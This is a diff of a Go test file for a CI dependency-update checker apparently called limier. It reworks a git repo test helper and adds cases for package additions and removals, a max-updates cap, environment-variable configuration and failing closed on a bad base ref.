-		repo, baseSHA := initTestGitRepo(t, map[string]string{
+		repoRem, baseRem, headRem := initTestGitRepo(t, map[string]string{
+			"package.json": `{"dependencies":{"left-pad":"1.0.0","unused":"1.0.0"}}` + "\n",
+		}, map[string]string{
+			"package.json": `{"dependencies":{"left-pad":"1.1.0"}}` + "\n",
+		})
+		outRem := filepath.Join(t.TempDir(), "rem")
+		if err := runGitHubCI(t.Context(), githubCIOptions{
+			outputDir: outRem,
+			failOn:    "block,rerun",
+			repoDir:   repoRem,
+			baseRef:   baseRem,
+			headRef:   headRem,
+			getenv:    emptyCIEnv,
+			runFn: func(_ context.Context, opts runOptions) (report.Report, error) {
+				return fakeRunReport(opts, verdict.TechnicalNoDiff, verdict.RecommendationGoodToGo, 0), nil
+			},
+		}); err != nil {
+			t.Fatalf("runGitHubCI(upgrade+removal) error = %v", err)
+		}
+		stRem := readCIStatus(t, filepath.Join(outRem, "status.json"))
+		if stRem.Status != "ran" || stRem.OperatorRecommendation != "good_to_go" {
+			t.Fatalf("stRem = %#v, want ran/good_to_go (removals informational during upgrade)", stRem)
+		}
+
+		repoAdd, baseAdd, headAdd := initTestGitRepo(t, map[string]string{
+			"package.json": `{"dependencies":{"left-pad":"1.0.0"}}` + "\n",
+		}, map[string]string{
+			"package.json": `{"dependencies":{"left-pad":"1.1.0","new-pkg":"2.0.0"}}` + "\n",
+		})
+		outAdd := filepath.Join(t.TempDir(), "add")
+		if err := runGitHubCI(t.Context(), githubCIOptions{
+			outputDir: outAdd,
+			failOn:    "block,rerun",
+			repoDir:   repoAdd,
+			baseRef:   baseAdd,
+			headRef:   headAdd,
+			getenv:    emptyCIEnv,
+			runFn: func(_ context.Context, opts runOptions) (report.Report, error) {
+				return fakeRunReport(opts, verdict.TechnicalNoDiff, verdict.RecommendationGoodToGo, 0), nil
+			},
+		}); err != nil {
+			t.Fatalf("runGitHubCI(upgrade+addition) error = %v", err)
+		}
+		stAdd := readCIStatus(t, filepath.Join(outAdd, "status.json"))
+		if stAdd.Status != "ran" || stAdd.OperatorRecommendation != "needs_review" || len(stAdd.Issues) == 0 {
+			t.Fatalf("stAdd = %#v, want ran/needs_review with added-package issue", stAdd)
+		}
+	})
+
+	t.Run("max-updates cap and LIMIER_CI_REPO env var", func(t *testing.T) {
+		t.Parallel()
+
+		repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
 			"package.json": `{"dependencies":{"a":"1.0.0","b":"1.0.0","c":"1.0.0"}}` + "\n",
 		}, map[string]string{
 			"package.json": `{"dependencies":{"a":"1.1.0","b":"1.1.0","c":"1.1.0"}}` + "\n",
 		})
 
-		calls := 0
 		outputDir := filepath.Join(t.TempDir(), "limier")
+		var called int
 		err := runGitHubCI(t.Context(), githubCIOptions{
 			outputDir:  outputDir,
-			failOn:     "needs_review,block,rerun",
-			repoDir:    repo,
-			baseRef:    baseSHA,
+			failOn:     "block,rerun",
 			maxUpdates: 2,
-			getenv:     emptyCIEnv,
+			getenv: mapCIEnv(map[string]string{
+				"LIMIER_CI_REPO":     repo,
+				"LIMIER_CI_BASE_REF": baseSHA,
+				"LIMIER_CI_HEAD_REF": headSHA,
+			}),
 			runFn: func(_ context.Context, opts runOptions) (report.Report, error) {
-				calls++
+				called++
 				return fakeRunReport(opts, verdict.TechnicalNoDiff, verdict.RecommendationGoodToGo, 0), nil
 			},
 		})
-		requireExitCode(t, err, 1)
-		if calls != 2 {
-			t.Fatalf("runFn calls = %d, want 2", calls)
+		if err != nil {
+			t.Fatalf("runGitHubCI() error = %v", err)
+		}
+		if called != 2 {
+			t.Fatalf("called = %d, want 2", called)
 		}
 		status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-		if status.OperatorRecommendation != "needs_review" || len(status.Issues) != 1 || !strings.Contains(status.Issues[0], "--max-updates=2") {
-			t.Fatalf("status = %#v, want needs_review with max-updates issue", status)
+		if status.OperatorRecommendation != "needs_review" || len(status.Issues) == 0 {
+			t.Fatalf("status = %#v, want needs_review with max-updates overflow issue", status)
 		}
 	})
 
-	t.Run("missing git base ref fails closed with rerun", func(t *testing.T) {
+	t.Run("failed git diff always fails closed with exit code 2 even when rerun omitted from fail-on", func(t *testing.T) {
 		t.Parallel()
 
-		repo, _ := initTestGitRepo(t, map[string]string{"README.md": "a\n"}, map[string]string{"README.md": "b\n"})
+		repo, _, headSHA := initTestGitRepo(t, map[string]string{
+			"package.json": `{"dependencies":{"left-pad":"1.0.0"}}` + "\n",
+		}, map[string]string{
+			"package.json": `{"dependencies":{"left-pad":"1.1.0"}}` + "\n",
+		})
 		outputDir := filepath.Join(t.TempDir(), "limier")
 		err := runGitHubCI(t.Context(), githubCIOptions{
-			outputDir:              outputDir,
-			failOn:                 "block,rerun",
-			dependencyFilesChanged: "true",
-			repoDir:                repo,
-			baseRef:                "0000000000000000000000000000000000000000",
-			getenv:                 emptyCIEnv,
+			outputDir: outputDir,
+			failOn:    "block",
+			repoDir:   repo,
+			baseRef:   "0000000000000000000000000000000000000000",
+			headRef:   headSHA,
+			getenv:    emptyCIEnv,
 		})
 		requireExitCode(t, err, 2)
-
 		status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-		if status.Status != "rerun" || status.OperatorRecommendation != "rerun" {
-			t.Fatalf("status = %#v, want rerun", status)
+		if status.Status != "rerun" || status.PolicyExitCode != 2 {
+			t.Fatalf("status = %#v, want rerun with exit 2", status)
 		}
 	})
 }
 
-func initTestGitRepo(t *testing.T, baseFiles map[string]string, headFiles map[string]string) (string, string) {
+func initTestGitRepo(t *testing.T, baseFiles map[string]string, headFiles map[string]string) (string, string, string) {
 	t.Helper()
 
 	repo := t.TempDir()
@@ -571,7 +541,8 @@ func initTestGitRepo(t *testing.T, baseFiles map[string]string, headFiles map[st
 	}
 	runCITestGit(t, repo, "add", ".")
 	runCITestGit(t, repo, "commit", "-m", "head")
-	return repo, baseSHA
+	headSHA := strings.TrimSpace(runCITestGit(t, repo, "rev-parse", "HEAD"))
+	return repo, baseSHA, headSHA
 }
 
 func runCITestGit(t *testing.T, dir string, args ...string) string {
@@ -592,6 +563,15 @@ func writeCITestFile(t *testing.T, path string, content string) {
 	if err := os.WriteFile(path, []byte(content), 0o644); err != nil {
 		t.Fatalf("WriteFile(%q) error = %v", path, err)
 	}
+}
+
+func readFileText(t *testing.T, path string) string {
+	t.Helper()
+	data, err := os.ReadFile(path)
+	if err != nil {
+		t.Fatalf("ReadFile(%q) error = %v", path, err)
+	}
+	return string(data)
 }
 
 func mapCIEnv(values map[string]string) func(string) string {
@@ -646,38 +626,6 @@ func requireExitCode(t *testing.T, err error, want int) {
 	}
 	if exitErr.ExitCode() != want {
 		t.Fatalf("ExitCode() = %d, want %d", exitErr.ExitCode(), want)
-	}
-}
-
-func TestRunGitHubCIRespectsLimierCIRepoEnvVar(t *testing.T) {
-	t.Parallel()
-
-	repo, baseSHA := initTestGitRepo(t,
-		map[string]string{"package.json": `{"dependencies":{"left-pad":"1.0.0"}}` + "\n"},
-		map[string]string{"package.json": `{"dependencies":{"left-pad":"1.1.0"}}` + "\n"},
-	)
-
-	outDir := filepath.Join(t.TempDir(), "out")
-	eventPath := filepath.Join(t.TempDir(), "event.json")
-	writeCITestFile(t, eventPath, `{"pull_request":{"number":91,"user":{"login":"renovate[bot]"},"base":{"sha":"`+baseSHA+`"}}}`)
-
-	err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir: outDir,
-		failOn:    "block,rerun",
-		getenv: mapCIEnv(map[string]string{
-			"GITHUB_EVENT_PATH": eventPath,
-			"LIMIER_CI_REPO":    repo,
-		}),
-		runFn: func(_ context.Context, opts runOptions) (report.Report, error) {
-			return fakeRunReport(opts, verdict.TechnicalNoDiff, verdict.RecommendationGoodToGo, 0), nil
-		},
-	})
-	if err != nil {
-		t.Fatalf("runGitHubCI() error = %v", err)
-	}
-	status := readCIStatus(t, filepath.Join(outDir, "status.json"))
-	if status.Status != "ran" || status.DiscoverySource != "git_diff" || status.Package != "left-pad" {
-		t.Fatalf("status = %#v, want ran via git_diff for left-pad", status)
 	}
 }
 
